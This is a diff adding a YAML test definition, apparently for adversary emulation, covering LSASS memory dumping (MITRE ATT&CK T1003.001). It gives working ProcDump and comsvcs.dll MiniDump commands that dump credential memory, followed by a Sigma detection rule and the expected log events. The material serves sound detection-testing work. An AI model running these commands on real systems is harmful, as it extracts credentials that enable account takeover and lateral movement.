@@ -1,0 +1,48 @@
+id: "T1003.001"
+name: "LSASS Memory Dump"
+tactic: "credential_access"
+platform: "windows"
+description: "Dump LSASS process memory to extract credential material"
+mitre_attack:
+  tactic: "Credential Access"
+  tactic_id: "TA0006"
+  technique: "OS Credential Dumping"
+  subtechnique: "LSASS Memory"
+atomic_tests:
+  - name: "ProcDump LSASS Dump"
+    command: "procdump.exe -ma lsass.exe C:\\Windows\\Temp\\lsass_dump.dmp -accepteula"
+    cleanup: "del /f C:\\Windows\\Temp\\lsass_dump.dmp"
+    elevation_required: true
+    supported_platforms:
+      - "windows"
+  - name: "Comsvcs.dll MiniDump"
+    command: "powershell.exe -Command \"rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).Id C:\\Windows\\Temp\\lsass_mini.dmp full\""
+    cleanup: "del /f C:\\Windows\\Temp\\lsass_mini.dmp"
+    elevation_required: true
+    supported_platforms:
+      - "windows"
+detection:
+  sigma_rule: |
+    title: LSASS Memory Dump Indicators
+    logsource:
+      category: process_creation
+      product: windows
+    detection:
+      selection_procdump:
+        Image|endswith: '\procdump.exe'
+        CommandLine|contains: 'lsass'
+      selection_comsvcs:
+        CommandLine|contains|all:
+          - 'comsvcs.dll'
+          - 'MiniDump'
+      condition: selection_procdump or selection_comsvcs
+  expected_logs:
+    - source: "Sysmon"
+      event_id: 10
+      description: "Process access to lsass.exe with PROCESS_VM_READ"
+    - source: "Security"
+      event_id: 4688
+      description: "Process creation for procdump.exe or rundll32.exe"
+    - source: "Sysmon"
+      event_id: 11
+      description: "File creation of .dmp file in Temp directory"
